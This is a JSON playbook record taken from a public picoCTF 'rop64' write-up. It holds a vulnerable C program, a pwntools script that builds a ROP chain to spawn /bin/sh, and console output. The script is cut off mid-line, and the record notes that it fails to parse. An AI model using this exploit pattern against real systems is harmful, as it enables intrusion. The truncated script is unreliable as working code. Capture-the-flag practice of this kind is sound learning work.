@@ -1,0 +1,168 @@
+{
+  "id": "dvd848-ctfs-85f3b785d9f6",
+  "technique_id": "TECH-383639386C132E05",
+  "name": "rop64",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Time for the classic ROP in 64-bit. Can you exploit this program to get a flag?",
+  "concept": "Time for the classic ROP in 64-bit. Can you exploit this program to get a flag?",
+  "objective": "Reproduce the documented solution for rop64 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/rop64.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2019_picoCTF/rop64.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:54:53.470254+00:00",
+    "content_sha256": "b86a24cb4dcdad4e70db1e52fe02eb51d697e368fdcd3444dca7bfb57e0d8920",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "4f8235803c82baa3ac0bd665a17e1e24719793720c6301d5bd15045cc48611cb",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: '(' was never closed (<step-2>, line 103)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/rop64.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/rop64.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:54:53.470299+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "rop64",
+      "rop",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Time for the classic ROP in 64-bit. Can you exploit this program to get a flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nvoid vuln() {\n  char buf[16];\n  printf(\"Can you ROP your way out of this?\\n\");\n  return gets(buf);\n\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n\n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This is the follow-up for rop32 and is solved using the same strategy (using ROPGadget to generate a ROP chain). Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/rop64_1_3a135066aff0c433faf93765baaa584d/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     amd64-64-little\n# RELRO:    Partial RELRO\n# Stack:    Canary found\n# NX:       NX enabled\n# PIE:      No PIE (0x400000)\n\nimport os\nfrom struct import pack\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Can you ROP your way out of this?\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(50, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {} ({}-byte architecture)\".format(offset, exe.bytes))\n    return offset\n\ndef get_rop(overflow_offset):\n    # execve generated by ROPgadget\n    # ROPgadget --binary ./vuln  --ropchain --badbytes 0a\n    \n    p = ''\n\n    p += pack('<Q', 0x00000000004100d3) # pop rsi ; ret\n    p += pack('<Q', 0x00000000006b90e0) # @ .data\n    p += pack('<Q', 0x00000000004156f4) # pop rax ; ret\n    p += '/bin//sh'\n    p += pack('<Q', 0x000000000047f561) # mov qword ptr [rsi], rax ; ret\n    p += pack('<Q', 0x00000000004100d3) # pop rsi ; ret\n    p += pack('<Q', 0x00000000006b90e8) # @ .data + 8\n    p += pack('<Q', 0x0000000000444c50) # xor rax, rax ; ret\n    p += pack('<Q', 0x000000000047f561) # mov qword ptr [rsi], rax ; ret\n    p += pack('<Q', 0x0000000000400686) # pop rdi ; ret\n    p += pack('<Q', 0x00000000006b90e0) # @ .data\n    p += pack('<Q', 0x00000000004100d3) # pop rsi ; ret\n    p += pack('<Q', 0x00000000006b90e8) # @ .data + 8\n    p += pack('<Q', 0x00000000004499b5) # pop rdx ; ret\n    p += pack('<Q', 0x00000000006b90e8) # @ .data + 8\n    p += pack('<Q', 0x0000000000444c50) # xor rax, rax ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x0",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/rop64# python exploit.py\n[*] '/media/sf_CTFs/pico/rop64/vuln'\n    Arch:     amd64-64-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x400000)\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.2pDYAyOQ8T'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/rop64_1_3a135066aff0c433faf93765baaa584d'\n[+] Starting local process '/media/sf_CTFs/pico/rop64/vuln': pid 1265\n[*] Process '/media/sf_CTFs/pico/rop64/vuln' stopped with exit code -11 (SIGSEGV) (pid 1265)\n[+] Parsing cor",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Time for the classic ROP in 64-bit. Can you exploit this program to get a flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nvoid vuln() {\n  char buf[16];\n  printf(\"Can you ROP your way out of this?\\n\");\n  return gets(buf);\n\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n\n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This is the follow-up for rop32 and is solved using the same strategy (using ROPGadget to generate a ROP chain). Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/rop64_1_3a135066aff0c433faf93765baaa584d/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     amd64-64-little\n# RELRO:    Partial RELRO\n# Stack:    Canary found\n# NX:       NX enabled\n# PIE:      No PIE (0x400000)\n\nimport os\nfrom struct import pack\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Can you ROP your way out of this?\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(50, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {} ({}-byte architecture)\".format(offset, exe.bytes))\n    return offset\n\ndef get_rop(overflow_offset):\n    # execve generated by ROPgadget\n    # ROPgadget --binary ./vuln  --ropchain --badbytes 0a\n    \n    p = ''\n\n    p += pack('<Q', 0x00000000004100d3) # pop rsi ; ret\n    p += pack('<Q', 0x00000000006b90e0) # @ .data\n    p += pack('<Q', 0x00000000004156f4) # pop rax ; ret\n    p += '/bin//sh'\n    p += pack('<Q', 0x000000000047f561) # mov qword ptr [rsi], rax ; ret\n    p += pack('<Q', 0x00000000004100d3) # pop rsi ; ret\n    p += pack('<Q', 0x00000000006b90e8) # @ .data + 8\n    p += pack('<Q', 0x0000000000444c50) # xor rax, rax ; ret\n    p += pack('<Q', 0x000000000047f561) # mov qword ptr [rsi], rax ; ret\n    p += pack('<Q', 0x0000000000400686) # pop rdi ; ret\n    p += pack('<Q', 0x00000000006b90e0) # @ .data\n    p += pack('<Q', 0x00000000004100d3) # pop rsi ; ret\n    p += pack('<Q', 0x00000000006b90e8) # @ .data + 8\n    p += pack('<Q', 0x00000000004499b5) # pop rdx ; ret\n    p += pack('<Q', 0x00000000006b90e8) # @ .data + 8\n    p += pack('<Q', 0x0000000000444c50) # xor rax, rax ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x00000000004749c0) # add rax, 1 ; ret\n    p += pack('<Q', 0x0",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/rop64# python exploit.py\n[*] '/media/sf_CTFs/pico/rop64/vuln'\n    Arch:     amd64-64-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x400000)\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.2pDYAyOQ8T'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/rop64_1_3a135066aff0c433faf93765baaa584d'\n[+] Starting local process '/media/sf_CTFs/pico/rop64/vuln': pid 1265\n[*] Process '/media/sf_CTFs/pico/rop64/vuln' stopped with exit code -11 (SIGSEGV) (pid 1265)\n[+] Parsing cor",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:54:53.846157+00:00",
+  "updated_at": "2026-11-26T14:20:16.489794+00:00"
+}
